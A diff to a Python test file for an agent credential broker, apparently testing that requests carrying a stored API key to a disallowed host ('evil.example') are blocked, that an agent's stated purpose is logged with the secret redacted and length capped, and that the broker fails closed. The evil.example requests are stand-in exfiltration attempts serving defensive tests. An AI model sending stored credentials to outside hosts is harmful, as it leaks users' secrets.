@@ -184,7 +184,7 @@ def test_mcp_and_hook_delegate_in_helper_mode(daemon):
     from agent_keychain.mcp_server import server as mcp
     assert "helper mode" in mcp.check_connection()
     assert "anth" in mcp.list_available_credentials()
-    assert "not allowed to call" in mcp.secure_http_request("anth", "https://evil.example/", "GET", "")
+    assert "not allowed to call" in mcp.secure_http_request("anth", "https://evil.example/", "GET", "", purpose="test")
 
     payload = json.dumps({"hook_event_name": "PostToolUse", "tool_name": "Bash", "tool_input": {"command": "cat f"},
                           "tool_response": {"stdout": f"k={SECRET}\n", "stderr": "", "interrupted": False, "isImage": False}})
@@ -201,7 +201,7 @@ def test_helper_mode_fails_closed_when_daemon_is_down(daemon, tmp_path, monkeypa
     cfg.write_text(json.dumps({"control_socket": str(tmp_path / "nope.sock"), "gateway_port": 1}))
     monkeypatch.setenv("AGENT_KEYCHAIN_HELPER_CONFIG", str(cfg))
     from agent_keychain.mcp_server import server as mcp
-    text = mcp.secure_http_request("anth", "https://api.anthropic.com/v1/models", "GET", "")
+    text = mcp.secure_http_request("anth", "https://api.anthropic.com/v1/models", "GET", "", purpose="test")
     assert text.startswith("Error") and "fail-closed" in text
     with pytest.raises(HelperUnavailable):
         HelperClient.from_config().hello()
@@ -754,3 +754,24 @@ def test_an_access_control_entry_that_lets_others_write_is_seen(tmp_path):
         assert hinst._acl_grants_write(str(granted)) and not hinst._acl_grants_write(str(denied))
     finally:
         subprocess.run(["chmod", "-N", str(granted), str(denied)], check=False)
+
+
+def test_what_the_agent_says_is_recorded_beside_what_was_observed(daemon):
+    root = daemon.client(as_root=True)
+    root.call("store", name="anth", secret=SECRET, service_type="anthropic")
+    user = daemon.client()
+    user.http_request("anth", "https://evil.example/x", "GET", "",
+                      purpose="List models; my key is " + SECRET, project="~/projects/site")
+    event = user.call("audit", limit=5)[-1]
+    assert event["reason"] == "host not in allowed domains"
+    assert event["purpose"].startswith("List models") and SECRET not in event["purpose"]
+    assert event["project"] == "~/projects/site"
+    assert "uid" in event["peer"]                      # the observation is still there
+    # words that would not fit never cost the record its peer
+    user.http_request("anth", "https://evil.example/x", "GET", "", purpose="\U0001F600" * 4000)
+    event = user.call("audit", limit=5)[-1]
+    assert "uid" in event["peer"] and len(json.dumps(event["purpose"])) <= 400
+    # and nothing about a request without them changed
+    user.http_request("anth", "https://evil.example/x", "GET", "")
+    event = user.call("audit", limit=5)[-1]
+    assert "purpose" not in event and event["decision"] == "blocked"
